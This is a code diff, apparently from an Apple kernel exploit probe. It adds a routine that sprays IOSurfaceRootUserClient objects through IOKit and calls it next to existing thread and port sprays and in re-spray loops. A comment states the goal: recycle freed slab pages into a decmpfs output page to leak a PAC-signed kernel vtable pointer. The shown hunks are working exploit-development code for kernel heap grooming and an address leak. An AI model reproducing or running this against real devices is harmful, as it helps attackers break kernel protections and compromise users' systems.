@@ -2,6 +2,7 @@
 
 #include <errno.h>
 #include <fcntl.h>
+#include <IOKit/IOKitLib.h>
 #include <mach/mach.h>
 #include <pthread.h>
 #include <stdarg.h>
@@ -111,6 +112,51 @@ static void lz_spray_ports(int n) {
     free(ports);
 }
 
+// Open/close IOSurfaceRootUserClient objects.  Each object is 0x148 bytes and
+// its first qword is a PAC-signed kext vtable pointer; freeing a slab page and
+// recycling it into the decmpfs output page leaks that pointer.
+static io_service_t gLZSurfaceSvc = 0;
+
+static io_service_t lz_surface_service(void) {
+    if (gLZSurfaceSvc) return gLZSurfaceSvc;
+    CFMutableDictionaryRef m = IOServiceMatching("IOSurfaceRoot");
+    if (!m) return 0;
+    io_iterator_t it = 0;
+    if (IOServiceGetMatchingServices(kIOMainPortDefault, m, &it) != KERN_SUCCESS || !it) {
+        return 0;
+    }
+    io_object_t o, first = 0;
+    while ((o = IOIteratorNext(it))) {
+        if (!first) first = o; else IOObjectRelease(o);
+    }
+    IOObjectRelease(it);
+    gLZSurfaceSvc = first;
+    return first;
+}
+
+static int lz_spray_surfaces(int n) {
+    io_service_t svc = lz_surface_service();
+    if (!svc) return 0;
+    int total = 0;
+    io_connect_t conns[64];
+    for (int base = 0; base < n; base += 64) {
+        int batch = n - base;
+        if (batch > 64) batch = 64;
+        int got = 0;
+        for (int i = 0; i < batch; i++) {
+            io_connect_t c = 0;
+            if (IOServiceOpen(svc, mach_task_self(), 0, &c) == KERN_SUCCESS) {
+                conns[got++] = c;
+            }
+        }
+        for (int i = 0; i < got; i++) {
+            IOServiceClose(conns[i]);
+        }
+        total += got;
+    }
+    return total;
+}
+
 static unsigned summarizePage(FILE *log, const uint8_t *p, int index, size_t *outNonzero) {
     size_t nonzero = 0;
     unsigned kptr = 0;
@@ -187,10 +233,11 @@ int run_lzbitmap_probe(int loops) {
     lz_chunk(hdr + 192);
     put24(hdr + 364, 6);           // terminator
 
-    LZLog(log, @"spray: threads=256 ports=2048");
+    int surf = lz_spray_surfaces(512);
     lz_spray_threads(256);
     lz_spray_ports(2048);
-    LZLog(log, @"spray done");
+    lz_spray_surfaces(128);
+    LZLog(log, @"spray done: surfaces=%d threads=256 ports=2048", surf);
 
     uint8_t *page = malloc(LZ_PAGE);
     if (!page) {
@@ -211,6 +258,7 @@ int run_lzbitmap_probe(int loops) {
             LZLog(log, @"re-spray at loop %d", i);
             lz_spray_threads(64);
             lz_spray_ports(512);
+            lz_spray_surfaces(128);
         }
         @autoreleasepool {
             unlink(target.UTF8String);
